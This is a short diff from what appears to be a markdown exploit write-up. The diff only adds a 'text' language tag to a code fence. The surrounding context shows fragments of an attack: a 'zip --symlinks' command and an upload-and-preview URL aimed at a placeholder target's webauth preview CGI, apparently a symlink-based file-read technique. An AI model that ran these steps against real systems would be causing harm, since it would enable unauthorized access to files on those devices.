@@ -68,7 +68,7 @@ zip --symlinks -r ../wp2.zip *
 
 **Step 3 — Upload + preview:**
 
-```
+```text
 https://target.example.com/webauth_example_preview.cgi?zname=wp2.zip&hname=exp.htm
 ```
 
